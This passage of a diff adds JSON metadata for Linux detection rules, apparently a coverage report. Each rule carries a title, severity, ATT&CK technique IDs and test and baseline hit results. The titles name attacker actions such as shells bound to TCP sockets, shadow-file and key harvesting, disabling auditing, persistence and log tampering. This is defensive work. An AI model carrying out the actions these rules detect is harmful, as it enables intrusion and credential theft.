+      "title": "Interactive Shell Redirected to a TCP Socket",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1059.004",
+        "T1095"
+      ],
+      "file": "command_and_control/shell_redirected_to_tcp.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "a94ed8f6-242c-5bd7-a326-55c15712f9b3",
+      "title": "Recursive Search for Passwords in Files",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1552.001"
+      ],
+      "file": "credential_access/credentials_grep.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "6a8d4cd4-f9ac-5bc5-ba80-493120340aef",
+      "title": "Password Passed to SSH on the Command Line",
+      "level": "low",
+      "kind": "detection",
+      "techniques": [
+        "T1110.001",
+        "T1552.001"
+      ],
+      "file": "credential_access/password_on_command_line_sshpass.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "3569b9eb-2ea7-5a4e-94d6-d8e348be7f50",
+      "title": "Search for SSH or TLS Private Keys",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1552.004"
+      ],
+      "file": "credential_access/private_key_search.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "46356012-6c80-5fc1-8cca-16e79745fb0d",
+      "title": "Process Memory Read Through /proc",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1003.007"
+      ],
+      "file": "credential_access/proc_mem_access.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "2e576361-1774-5032-820f-d56338a3f91f",
+      "title": "Another Process Memory Opened or Read (eBPF)",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1003.007"
+      ],
+      "file": "credential_access/process_memory_read_ebpf.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "eb595bcc-7fe5-5917-9f03-e13f9ed97ebe",
+      "title": "Shadow File Named on Command Line",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1003.008"
+      ],
+      "file": "credential_access/shadow_dump_command_line.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "c33297f1-3d61-5d9c-9219-92ed9150a33c",
+      "title": "Shadow File Read by Unexpected Process",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1003.008"
+      ],
+      "file": "credential_access/shadow_read_by_unexpected_process.yml",
+      "test_sessions_hit": 3,
+      "baseline_hit": false
+    },
+    {
+      "id": "1600a9b2-116d-5846-b61b-c13264f06c46",
+      "title": "Shell History Read for Secrets",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1552.003"
+      ],
+      "file": "credential_access/shell_history_harvest.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "fa9cc973-9a28-531a-85df-53bdef3248c4",
+      "title": "Repeated Failed Logins for One Account",
+      "level": "high",
+      "kind": "correlation",
+      "techniques": [
+        "T1110.001"
+      ],
+      "file": "credential_access/ssh_password_guessing.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "0582c763-d917-51aa-87aa-cc8b07741379",
+      "title": "auditctl Used to Delete Rules or Disable Auditing",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1685.004"
+      ],
+      "file": "defense_impairment/audit_control_tool_used.yml",
+      "test_sessions_hit": 3,
+      "baseline_hit": false
+    },
+    {
+      "id": "9b09f485-b1ac-5f13-8fb4-edc61cc9d409",
+      "title": "Audit Daemon Stopped",
+      "level": "critical",
+      "kind": "detection",
+      "techniques": [
+        "T1685"
+      ],
+      "file": "defense_impairment/audit_daemon_stopped.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "b0eb7c00-3454-5312-b08a-f3323e625ded",
+      "title": "Audit Rules Removed",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1685.004"
+      ],
+      "file": "defense_impairment/audit_rules_removed.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "211be893-a08e-51f1-bcdf-bb4874d5d95e",
+      "title": "Kernel Auditing Disabled",
+      "level": "critical",
+      "kind": "detection",
+      "techniques": [
+        "T1685.004"
+      ],
+      "file": "defense_impairment/auditing_disabled.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "bffaf5a2-c4a2-5cd3-ad0f-582b90361f62",
+      "title": "Immutable or Append-Only Attribute Changed",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1222.002"
+      ],
+      "file": "defense_impairment/immutable_attribute_changed.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "bd80f3fe-6dee-5cfb-9bcf-70b25fc8aced",
+      "title": "Login Records Modified Outside the Login Stack",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1685.006"
+      ],
+      "file": "defense_impairment/login_records_wiped.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "57bd4191-40de-59d8-a89e-b1d50940971c",
+      "title": "Security or Logging Agent Killed",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1685"
+      ],
+      "file": "defense_impairment/security_tool_killed.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "23cf914a-40ea-580e-aa20-d9c97809fac7",
+      "title": "Burst of Host Discovery Commands",
+      "level": "low",
+      "kind": "correlation",
+      "techniques": [
+        "T1033",
+        "T1049",
+        "T1057",
+        "T1082"
+      ],
+      "file": "discovery/discovery_burst.yml",
+      "test_sessions_hit": 0,
+      "baseline_hit": true
+    },
+    {
+      "id": "aee11a0b-4c5f-5f63-a426-fdc8a69c3e16",
+      "title": "Port Sweep from a Single Process",
+      "level": "high",
+      "kind": "correlation",
+      "techniques": [
+        "T1046"
+      ],
+      "file": "discovery/port_sweep.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "c1a01005-3fc9-5bca-bc75-c45a36f9c6bc",
+      "title": "Search for UID 0 Accounts",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1087.001"
+      ],
+      "file": "discovery/privileged_account_enumeration.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "630ba2ba-859b-5750-8d27-547a3990ecab",
+      "title": "Security Tool Enumeration",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1518.001"
+      ],
+      "file": "discovery/security_tool_enumeration.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "ff552054-8132-5741-ac48-265683055275",
+      "title": "Base64 Decoded Straight into a Shell",
+      "level": "high",
+      "kind": "correlation",
+      "techniques": [
+        "T1059.004",
+        "T1140"
+      ],
+      "file": "execution/decode_then_shell.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "347fc7e2-adf8-5340-acfa-ac9bc9b2b12b",
+      "title": "Program Executed from a World-Writable Directory",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1059.004"
+      ],
+      "file": "execution/exec_from_temp_directory.yml",
+      "test_sessions_hit": 7,
+      "baseline_hit": false
+    },
+    {
+      "id": "98e8080f-0f1e-5ffb-9b4a-63d64ae2d3e3",
+      "title": "Python pty.spawn Shell",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1059.006"
+      ],
+      "file": "execution/python_pty_shell.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "ea8fa9da-94bf-5835-b75a-bf1bb42f14d3",
+      "title": "Shell Spawned by a Non-Shell Program (GTFOBins Pattern)",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1059.004"
+      ],
+      "file": "execution/shell_spawned_by_unusual_parent.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "381c9000-5122-57ed-9a9e-cf73d8e94737",
+      "title": "File Uploaded with curl or wget",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1048.003"
+      ],
+      "file": "exfiltration/http_file_upload.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "d2b9ebb4-f4a0-5cdd-8d45-a58be1009d4f",
+      "title": "Cryptominer Process",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1496.001"
+      ],
+      "file": "impact/cryptominer_process.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "1745a0ba-2714-579c-9743-8b04f90bc74d",
+      "title": "File Overwritten with dd from /dev/zero or /dev/urandom",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1485"
+      ],
+      "file": "impact/dd_overwrite_from_zero.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "c44f206d-5e26-578c-bdd9-2f98f795ac87",
+      "title": "Connection to a Common Mining Pool Port",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1496.001"
+      ],
+      "file": "impact/mining_pool_port.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "f72cb50e-81c4-59c0-93f2-5109f5a9a7c2",
+      "title": "SSH Session Opened",
+      "level": "low",
+      "kind": "detection",
+      "techniques": [
+        "T1021.004"
+      ],
+      "file": "lateral_movement/ssh_login_accepted.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "55b4df80-8abf-50be-b9c9-3375e3938ffe",
+      "title": "SSH Used to Run a Remote Command",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1021.004"
+      ],
+      "file": "lateral_movement/ssh_remote_command.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "b0bad258-0014-52ca-88d2-d194b50d374b",
+      "title": "At Job Scheduled",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1053.002"
+      ],
+      "file": "persistence/at_job_scheduled.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "2e4da3e5-ec7f-53c7-be42-682d77bd9baf",
+      "title": "SSH authorized_keys Modified",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1098.004"
+      ],
+      "file": "persistence/authorized_keys_modified.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "5588695f-c780-55b2-8cc1-077b8b1e6d43",
+      "title": "Cron Configuration Written",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1053.003"
+      ],
+      "file": "persistence/cron_file_written.yml",
+      "test_sessions_hit": 4,
+      "baseline_hit": false
+    },
+    {
+      "id": "64dbe1ec-a94f-5e6d-a5fa-e816ed764b57",
+      "title": "Crontab Replaced from a File or Editor",
+      "level": "low",
+      "kind": "detection",
+      "techniques": [
+        "T1053.003"
+      ],
+      "file": "persistence/crontab_installed_from_file.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "0e366b5b-9810-5091-bbbb-696b781654e5",
+      "title": "Account Added to a Group (shadow utilities)",
+      "level": "low",
+      "kind": "detection",
+      "techniques": [
+        "T1098.007"
+      ],
+      "file": "persistence/group_membership_added.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "96c42b4f-1cb2-51f9-8efb-f322fec9ff68",
+      "title": "Kernel Module Loaded from Outside the Module Tree",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1547.006"
+      ],
+      "file": "persistence/kernel_module_from_unusual_path.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "a94b88ca-6f5c-5863-9ab1-7ca0071c06ed",
+      "title": "Kernel Module Load Syscall",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1547.006"
+      ],
+      "file": "persistence/kernel_module_syscall.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "ecc87722-1d4e-515f-9801-88f1f19808a9",
+      "title": "Local Account Created",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1136.001"
+      ],
+      "file": "persistence/local_account_created.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "657163c5-2bcf-57d5-b3fc-4692e60edc72",
+      "title": "RC Boot Script Written",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1037.004"
+      ],
+      "file": "persistence/rc_script_written.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "0ef00284-5ac2-5ac7-b19b-879448e0e5c3",
+      "title": "Shell Startup File Modified",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1546.004"
+      ],
+      "file": "persistence/shell_profile_modified.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "ef408805-25fe-5d92-9948-c67e28b1d239",
+      "title": "Systemd Unit File Written",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1543.002"
+      ],
+      "file": "persistence/systemd_unit_written.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "b90b0ecc-eb2a-5855-8ca6-95ad649949a7",
+      "title": "Account Added to a Privileged Group",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1098.007"
+      ],
+      "file": "persistence/user_added_to_privileged_group.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "b671db33-a086-56bf-a865-4889527a3bc0",
+      "title": "Dangerous File Capability Granted",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1548.001"
+      ],
+      "file": "privilege_escalation/dangerous_capability_granted.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "c8a1f778-562e-598d-8a89-61eb319cf121",
+      "title": "Setuid or Setgid Bit Set",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1548.001"
+      ],
+      "file": "privilege_escalation/setuid_setgid_bit_set.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "197ac3d8-45d9-5c02-b3f1-5dee8482e677",
+      "title": "Sudoers Modified",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1548.003"
+      ],
+      "file": "privilege_escalation/sudoers_modified.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "5c0bc1c2-c545-5543-a5c4-e6cbbbe752f9",
+      "title": "Base64 Decoding on the Command Line",
+      "level": "low",
+      "kind": "detection",
+      "techniques": [
+        "T1140"
+      ],
+      "file": "stealth/base64_decode.yml",
+      "test_sessions_hit": 3,
+      "baseline_hit": true
+    },
+    {
+      "id": "0200581b-ec40-5219-80f1-bfc61c53de03",
+      "title": "Bash History Cleared in Memory (eBPF)",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1070.003"
+      ],
+      "file": "stealth/bash_history_cleared_ebpf.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "47c59287-0ee6-57fd-bae9-0f660f3d552a",
+      "title": "Execution from a Deceptively Named Directory",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1036.005",
+        "T1564.001"
+      ],
+      "file": "stealth/exec_from_deceptive_directory.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "880a33a0-7795-5024-9034-267c0c918dcf",
+      "title": "File Securely Deleted with shred",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1070.004"
+      ],
+      "file": "stealth/file_shredded.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "4ce23d32-3175-59d1-8664-e04ffc93b99b",
+      "title": "Hidden Directory Created in a Temp Location",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1564.001"
+      ],
+      "file": "stealth/hidden_directory_in_temp.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "4c3054ae-f341-5051-9027-358e3f60c2e8",
+      "title": "LD_PRELOAD or LD_AUDIT Pointing Outside System Library Folders (eBPF)",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1574.006"
+      ],
+      "file": "stealth/ld_preload_in_environment.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "c1162e6a-fd88-5948-8bf4-65316f66a5e2",
+      "title": "LD_PRELOAD of a System Library (eBPF)",
+      "level": "low",
+      "kind": "detection",
+      "techniques": [
+        "T1574.006"
+      ],
+      "file": "stealth/ld_preload_system_library.yml",
+      "test_sessions_hit": 3,
+      "baseline_hit": true
+    },
+    {
+      "id": "ec8b78db-000c-503c-bdca-00a90e7ef434",
+      "title": "Dynamic Linker Preload File Written",
+      "level": "critical",
+      "kind": "detection",
+      "techniques": [
+        "T1574.006"
+      ],
+      "file": "stealth/ld_so_preload_written.yml",
+      "test_sessions_hit": 1,
+      "baseline_hit": false
+    },
+    {
+      "id": "920d77fe-5c1d-5560-aee2-e79796918f07",
+      "title": "Shell History File Deleted, Truncated or Linked Away",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1070.003"
+      ],
+      "file": "stealth/shell_history_tampered.yml",
+      "test_sessions_hit": 3,
+      "baseline_hit": false
+    },
+    {
+      "id": "12c23137-2366-5601-a4a8-e359653a14d5",
+      "title": "System Process Name Running from a Temp Directory",
+      "level": "high",
+      "kind": "detection",
+      "techniques": [
+        "T1036.003",
+        "T1036.004"
+      ],
+      "file": "stealth/system_process_name_in_temp.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "79bc0318-e776-530c-83a1-08afb3983aeb",
+      "title": "File Timestamp Set Explicitly with touch",
+      "level": "medium",
+      "kind": "detection",
+      "techniques": [
+        "T1070.006"
+      ],
+      "file": "stealth/timestomp_command_line.yml",
+      "test_sessions_hit": 2,
+      "baseline_hit": false
+    },
+    {
+      "id": "2144bafd-19c5-5ed4-b357-8823b5f191d9",
+      "title": "File Timestamps Set to Explicit Values",
+      "level": "low",
+      "kind": "detection",
+      "techniques": [
+        "T1070.006"
+      ],
+      "file": "stealth/timestomp_syscall.yml",
+      "test_sessions_hit": 4,
+      "baseline_hit": true
+    }
+  ]
+}
